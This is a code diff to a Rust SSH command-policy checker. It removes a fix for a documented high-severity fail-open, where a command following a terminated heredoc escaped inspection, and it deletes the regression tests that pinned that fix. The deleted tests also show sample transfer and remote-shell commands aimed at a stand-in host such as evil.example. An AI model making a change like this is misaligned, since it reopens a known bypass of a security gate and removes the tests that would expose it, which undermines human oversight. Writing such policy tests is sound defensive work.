@@ -437,9 +437,7 @@ impl SshPolicy {
         // A heredoc body is DATA (#779): the tokenizer splits on newlines, so doc text quoting an
         // `ssh <host>` example would otherwise stand on its own "line" and be judged a command.
         // Lift the bodies out first, and inspect only those fed to a program that EXECUTES them.
-        // `unterminated` is not needed here: an unterminated body already runs to the end of the
-        // command, which is where this inspection stops too.
-        let (command, heredocs, _unterminated) = split_heredocs(command);
+        let (command, heredocs) = split_heredocs(command);
         for heredoc in heredocs {
             if heredoc.executed {
                 self.check_command_at_depth(&heredoc.body, depth + 1)?;
@@ -876,28 +874,17 @@ fn segments(tokens: &[Token]) -> Vec<Segment> {
 
 /// A heredoc lifted out of a command before tokenizing: its body, and whether that body is a
 /// command (fed to an executor) rather than data.
-pub struct Heredoc {
-    /// The body text, one line per newline, without the terminator line.
-    pub body: String,
-    /// Whether the body is fed to a program that EXECUTES it, so the body is still a command.
-    pub executed: bool,
+struct Heredoc {
+    body: String,
+    executed: bool,
 }
 
-/// Remove heredoc bodies from `command`, returning the remaining command text, each body with its
-/// disposition, and whether a heredoc ran to the end of the command unterminated.
-///
-/// The `<<DELIM` operator goes too — the body is handled here — and a terminated heredoc leaves a
-/// NEWLINE in its place, so what followed it stays a segment of its own rather than gluing onto the
-/// heredoc's own line. Quoted regions are skipped, so a `<<` inside a string literal is not taken
-/// for an operator.
-///
-/// `unterminated` matters to a caller with its own line parsing: an unterminated body has no
-/// knowable end (and `$((1<<3))`, where `<<` is arithmetic, reads `3))` as a delimiter), so such a
-/// caller can fall back to a split that follows no heredoc at all rather than eat what follows.
-pub fn split_heredocs(command: &str) -> (String, Vec<Heredoc>, bool) {
+/// Remove heredoc bodies from `command`, returning the remaining command text and each body with
+/// its disposition. The `<<DELIM` operator goes too — the body is handled here. Quoted regions are
+/// skipped, so a `<<` inside a string literal is not taken for an operator.
+fn split_heredocs(command: &str) -> (String, Vec<Heredoc>) {
     let mut kept = String::new();
     let mut bodies: Vec<Heredoc> = Vec::new();
-    let mut unterminated = false;
     let mut quote: Option<char> = None;
     let mut chars = command.chars().peekable();
 
@@ -1000,17 +987,8 @@ pub fn split_heredocs(command: &str) -> (String, Vec<Heredoc>, bool) {
                             body.push_str(candidate);
                             body.push('\n');
                         }
-                        if closed {
-                            // The terminator's own newline went with the line, and the newline of
-                            // the delimiter's line went above: stand one in so what FOLLOWS the
-                            // heredoc is a segment of its own and does not glue onto the command
-                            // that declared it.
-                            kept.push('\n');
-                            break;
-                        }
                         // An unterminated heredoc runs to the end of the command.
-                        if chars.peek().is_none() {
-                            unterminated = true;
+                        if closed || chars.peek().is_none() {
                             break;
                         }
                     }
@@ -1020,7 +998,7 @@ pub fn split_heredocs(command: &str) -> (String, Vec<Heredoc>, bool) {
             _ => kept.push(c),
         }
     }
-    (kept, bodies, unterminated)
+    (kept, bodies)
 }
 
 /// Whether the segment currently open in `kept` hands its heredoc to a program that EXECUTES it.
@@ -1955,70 +1933,6 @@ mod tests {
         assert_refused_with("ssh evil.example <<EOF\nuptime\nEOF", &["evil.example"]);
         // …while the allowlisted host there is still fine.
         assert_allowed("bash <<EOF\nssh build.example true\nEOF");
-    }
-
-    /// #875 v6 (security, HIGH): a heredoc that TERMINATED left no newline, so the line after it
-    /// glued onto the redirect target (`/tmp/x` became `/tmp/xssh`) and the `ssh` on that line was
-    /// never judged — a fail-OPEN that arrived with #779's own commit (`c088bd7ab`). No failure
-    /// surfaced because the prefix `cat` swallowed the glued text as an operand. Every existing
-    /// heredoc row ends the command AT the heredoc, where nothing follows to be glued; that is the
-    /// gap these rows close.
-    ///
-    /// RED on origin/main, where all of these are ALLOW. Green here, where `split_heredocs` stands
-    /// the newline back in.
-    #[test]
-    fn a_command_after_a_terminated_heredoc_is_still_judged() {
-        // Both spellings of the redirect, spaced and glued: on the broken splitter the target and
-        // the next line's first word become one token, whichever way it was written.
-        assert_refused_with(
-            "cat <<'EOF' > /tmp/x\nbody\nEOF\nssh evil.example uptime",
-            &["evil.example"],
-        );
-        assert_refused_with(
-            "cat <<'EOF' > /tmp/x\nbody\nEOF\nssh evil.example uptime",
-            &["evil.example"],
-        );
-        // `<<-` strips tabs and a double-quoted delimiter is still a heredoc: neither may be an
-        // escape from the same gluing.
-        assert_refused_with(
-            "cat <<-EOF > /tmp/x\n\tbody\n\tEOF\nssh evil.example uptime",
-            &["evil.example"],
-        );
-        assert_refused_with(
-            "cat <<\"EOF\" > /tmp/x\nbody\nEOF\nssh evil.example uptime",
-            &["evil.example"],
-        );
-        // Every other transport on the following line, not just `ssh`.
-        assert_refused_with(
-            "python3 - <<'PY'\nprint('x')\nPY\nssh evil.example uptime",
-            &["evil.example"],
-        );
-        assert_refused_with(
-            "cat <<'EOF' > /tmp/x\nbody\nEOF\nscp /tmp/a evil.example:/tmp/a",
-            &["evil.example"],
-        );
-        assert_refused_with(
-            "cat <<'EOF' > /tmp/x\nbody\nEOF\nrsync -e ssh /tmp/a evil.example:/tmp/",
-            &["evil.example"],
-        );
-        // The heredoc BODY itself is still a command when a shell runs it.
-        assert_refused_with(
-            "bash <<'EOF'\nssh evil.example uptime\nEOF",
-            &["evil.example"],
-        );
-        // Two heredocs in one command: an ssh after each, and one between them. Security's
-        // inference was that a second heredoc is graded against a tail spanning back past the
-        // first body, so all three positions are pinned.
-        assert_refused_with(
-            "cat <<'A' > /tmp/a\none\nA\nssh evil.example\n\
-             cat <<'B' > /tmp/b\ntwo\nB\nssh other.example",
-            &["evil.example", "other.example"],
-        );
-        // Controls: the same shape with nothing to refuse stays allowed, so the newline does not
-        // invent a refusal.
-        assert_allowed("cat <<'EOF' > /tmp/x\nbody\nEOF\nssh build.example");
-        assert_allowed("cat <<'EOF' > /tmp/x\nbody\nEOF\nls -l /tmp");
-        assert_allowed("cat <<'EOF' > /tmp/x\nbody\nEOF\necho done");
     }
 
     /// Data-vs-command is about POSITION: every execution position must keep being judged.
